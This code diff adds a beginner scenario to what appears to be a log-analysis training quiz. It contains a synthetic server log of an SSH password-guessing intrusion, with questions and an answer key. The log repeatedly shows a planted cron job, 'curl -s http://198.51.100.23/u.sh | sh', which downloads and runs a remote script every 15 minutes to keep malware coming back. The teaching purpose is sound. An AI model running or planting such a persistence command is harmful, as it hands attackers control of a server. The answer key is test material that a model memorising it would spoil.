@@ -420,5 +420,38 @@ export const SCENARIOS = [
     "a": "deploy"
    }
   ]
+ },
+ {
+  "id": "cron",
+  "title": "It keeps coming back",
+  "level": "Beginner",
+  "blurb": "An admin keeps deleting a strange program from a shop's server, but it always returns. Find out why.",
+  "text": "2026-12-16T08:02:11+00:00 shop-01 sshd[3156]: Accepted publickey for omar from 192.0.2.24 port 51002 ssh2\n2026-12-16T08:17:01+00:00 shop-01 CRON[3107]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n2026-12-16T08:30:01+00:00 shop-01 CRON[3142]: (backup) CMD (/usr/local/bin/nightly-backup --check)\n2026-12-16T08:41:03+00:00 shop-01 sshd[3163]: Failed password for webshop from 203.0.113.118 port 52001 ssh2\n2026-12-16T08:41:19+00:00 shop-01 sshd[3170]: Failed password for webshop from 203.0.113.118 port 52008 ssh2\n2026-12-16T08:41:36+00:00 shop-01 sshd[3177]: Failed password for webshop from 203.0.113.118 port 52015 ssh2\n2026-12-16T08:41:52+00:00 shop-01 sshd[3184]: Failed password for webshop from 203.0.113.118 port 52022 ssh2\n2026-12-16T08:42:10+00:00 shop-01 sshd[3191]: Failed password for webshop from 203.0.113.118 port 52029 ssh2\n2026-12-16T08:42:31+00:00 shop-01 sshd[3198]: Accepted password for webshop from 203.0.113.118 port 52040 ssh2\n2026-12-16T08:43:20+00:00 shop-01 crontab[3205]: (webshop) REPLACE (webshop)\n2026-12-16T08:44:02+00:00 shop-01 sshd[3212]: Disconnected from user webshop 203.0.113.118 port 52040\n2026-12-16T08:45:01+00:00 shop-01 CRON[3219]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T09:00:01+00:00 shop-01 CRON[3226]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T09:15:01+00:00 shop-01 CRON[3233]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T09:17:01+00:00 shop-01 CRON[3114]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n2026-12-16T09:30:01+00:00 shop-01 CRON[3240]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T09:45:01+00:00 shop-01 CRON[3247]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T09:50:12+00:00 shop-01 sudo:   omar : TTY=pts/0 ; PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/kill 3391\n2026-12-16T09:50:40+00:00 shop-01 sudo:   omar : TTY=pts/0 ; PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/rm -f /home/webshop/bin/sysupd\n2026-12-16T10:00:01+00:00 shop-01 CRON[3254]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T10:15:01+00:00 shop-01 CRON[3261]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T10:17:01+00:00 shop-01 CRON[3121]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n2026-12-16T10:30:01+00:00 shop-01 CRON[3149]: (backup) CMD (curl -fsS https://status.example.com/ping/backup)\n2026-12-16T10:30:01+00:00 shop-01 CRON[3268]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T10:45:01+00:00 shop-01 CRON[3275]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T11:00:01+00:00 shop-01 CRON[3282]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T11:15:01+00:00 shop-01 CRON[3289]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T11:17:01+00:00 shop-01 CRON[3128]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n2026-12-16T11:20:05+00:00 shop-01 sudo:   omar : TTY=pts/0 ; PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/kill 3622\n2026-12-16T11:20:31+00:00 shop-01 sudo:   omar : TTY=pts/0 ; PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/rm -f /home/webshop/bin/sysupd\n2026-12-16T11:30:01+00:00 shop-01 CRON[3296]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T11:45:01+00:00 shop-01 CRON[3303]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T12:00:01+00:00 shop-01 CRON[3310]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T12:05:44+00:00 shop-01 sudo:   omar : TTY=pts/0 ; PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/grep webshop /var/log/syslog\n2026-12-16T12:15:01+00:00 shop-01 CRON[3317]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)\n2026-12-16T12:17:01+00:00 shop-01 CRON[3135]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n2026-12-16T12:30:01+00:00 shop-01 CRON[3324]: (webshop) CMD (curl -s http://198.51.100.23/u.sh | sh)",
+  "questions": [
+   {
+    "q": "Which account did they guess the password for?",
+    "a": "webshop"
+   },
+   {
+    "q": "Which address does the timed job download from?",
+    "a": "198.51.100.23",
+    "also": [
+     "http://198.51.100.23",
+     "http://198.51.100.23/u.sh",
+     "198.51.100.23/u.sh"
+    ]
+   },
+   {
+    "q": "How many minutes apart does it run?",
+    "a": "15",
+    "also": [
+     "15 min",
+     "15 minutes",
+     "every 15 min",
+     "every 15 minutes"
+    ],
+    "why": "Deleting the program doesn't touch the job, so it's back within 15 minutes."
+   }
+  ]
  }
 ];
